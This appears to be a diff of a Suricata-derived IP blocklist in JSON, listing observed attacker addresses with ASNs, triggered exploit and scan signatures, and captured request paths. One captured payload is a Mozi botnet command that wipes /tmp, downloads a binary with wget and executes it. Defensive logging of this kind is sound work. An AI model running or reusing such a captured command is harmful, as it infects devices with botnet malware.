@@ -1,82 +1,13 @@
 {
-  "generated_at": "2026-12-22T13:00:00Z",
+  "generated_at": "2026-12-23T01:00:00Z",
   "ttl_days": 7,
   "scope": "suricata",
   "counts": {
-    "total": 133,
-    "v4": 127,
-    "v6": 6
+    "total": 138,
+    "v4": 131,
+    "v6": 7
   },
   "items": [
-    {
-      "ip": "159.223.113.50",
-      "family": "v4",
-      "first_seen": "2026-12-15T16:00:00Z",
-      "last_seen": "2026-12-15T16:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA TLS invalid SNI length"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "159.223.112.0/20"
-    },
-    {
-      "ip": "119.73.19.130",
-      "family": "v4",
-      "first_seen": "2026-12-15T15:00:00Z",
-      "last_seen": "2026-12-15T15:00:00Z",
-      "scenarios": [
-        "suricata/ET WEB_SERVER WGET Command Specifying Output in HTTP Headers"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "58470",
-      "asn_name": "Mobilink-Peering-AS-PK - IX Peering for Mobilink and Link Direct International.",
-      "asn_prefix": "119.73.19.0/24",
-      "payloads": [
-        "POST /HNAP1/"
-      ]
-    },
-    {
-      "ip": "4.148.240.235",
-      "family": "v4",
-      "first_seen": "2026-12-15T13:00:00Z",
-      "last_seen": "2026-12-15T13:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN Zmap User-Agent (Inbound)"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "4.144.0.0/12",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "GET /druid/index.html"
-      ]
-    },
-    {
-      "ip": "159.223.97.28",
-      "family": "v4",
-      "first_seen": "2026-12-15T16:00:00Z",
-      "last_seen": "2026-12-15T16:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA TLS invalid SNI length"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "159.223.96.0/20"
-    },
     {
       "ip": "2a06:4880:0000:0000:0000:0000:0000:0006",
       "family": "v6",
@@ -2436,6 +2367,175 @@
       "asn_prefix": "101.53.225.0/24",
       "payloads": [
         "GET /shell?cd+/tmp;rm+-rf+*;wget+http://192.168.1.1:8088/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws"
+      ]
+    },
+    {
+      "ip": "195.46.106.4",
+      "family": "v4",
+      "first_seen": "2026-12-22T22:00:00Z",
+      "last_seen": "2026-12-22T22:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT HackingTrio UA (Hello, World)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "12389",
+      "asn_name": "ROSTELECOM-AS PJSC Rostelecom",
+      "asn_prefix": "195.46.96.0/19",
+      "payloads": [
+        "POST /GponForm/diag_Form?images/"
+      ]
+    },
+    {
+      "ip": "176.31.229.28",
+      "family": "v4",
+      "first_seen": "2026-12-22T22:00:00Z",
+      "last_seen": "2026-12-22T22:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA FRAG IPv4 Fragmentation overlap"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "16276",
+      "asn_name": "OVH OVH SAS",
+      "asn_prefix": "176.31.0.0/16"
+    },
+    {
+      "ip": "20.42.81.166",
+      "family": "v4",
+      "first_seen": "2026-12-22T19:00:00Z",
+      "last_seen": "2026-12-22T19:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "20.40.0.0/13",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /"
+      ]
+    },
+    {
+      "ip": "20.83.36.11",
+      "family": "v4",
+      "first_seen": "2026-12-22T19:00:00Z",
+      "last_seen": "2026-12-22T19:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "20.64.0.0/10",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /portal/redlion"
+      ]
+    },
+    {
+      "ip": "91.147.108.110",
+      "family": "v4",
+      "first_seen": "2026-12-22T17:00:00Z",
+      "last_seen": "2026-12-22T17:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "58289",
+      "asn_name": "KazNetCom Kazakhstan Network Communication LLP",
+      "asn_prefix": "91.147.108.0/24",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "172.71.247.108",
+      "family": "v4",
+      "first_seen": "2026-12-22T17:00:00Z",
+      "last_seen": "2026-12-22T17:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING X-Forward-For Header Set to localhost"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "13335",
+      "asn_name": "CLOUDFLARENET - Cloudflare, Inc.",
+      "asn_prefix": "172.71.247.0/24",
+      "tags": [
+        "mwl:cdn=\"cloudflare\""
+      ],
+      "payloads": [
+        "GET /.git/config",
+        "GET /.git/HEAD"
+      ]
+    },
+    {
+      "ip": "2a06:4880:c000:0000:0000:0000:0000:00f9",
+      "family": "v6",
+      "first_seen": "2026-12-22T16:00:00Z",
+      "last_seen": "2026-12-22T16:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA IKE invalid proposal"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "211298",
+      "asn_name": "DRIFTNET Driftnet Ltd",
+      "asn_prefix": "2a06:4880::/32"
+    },
+    {
+      "ip": "142.67.249.79",
+      "family": "v4",
+      "first_seen": "2026-12-22T16:00:00Z",
+      "last_seen": "2026-12-22T16:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "11260",
+      "asn_name": "EASTLINK-HSI - EastLink",
+      "asn_prefix": "142.67.192.0/18",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "40.124.117.28",
+      "family": "v4",
+      "first_seen": "2026-12-23T00:00:00Z",
+      "last_seen": "2026-12-23T00:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "40.124.0.0/16",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /"
       ]
     }
   ]
